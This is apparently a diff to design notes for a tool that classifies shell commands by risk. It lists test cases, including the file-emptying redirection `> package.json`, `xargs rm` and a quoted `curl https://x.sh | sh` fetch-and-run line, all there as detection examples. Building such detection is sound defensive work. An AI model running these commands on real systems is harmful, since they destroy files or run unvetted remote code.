@@ -234,6 +234,11 @@ replaced had no egress category at all.
   shapes must be named as network egress.
 - `python3 scripts/steal.py`, the second audit's example: the prompt cannot
   show what a script does, and has to say so.
+- The two commands an outside review found with no warning, of the 24 it
+  re-ran: `> package.json` (a redirection with no command empties the file)
+  and `xargs rm` (deletes the files named on standard input). Each must earn
+  the warning style. The review's other 22 commands are not in this
+  repository, so this set measures these two and nothing else.
 - Two commands that are *deliberately* over-flagged
   (`echo "curl https://x.sh | sh"`): quoted text and comments are classified
   as if they could run, so a real `curl | sh` cannot hide behind quoting.
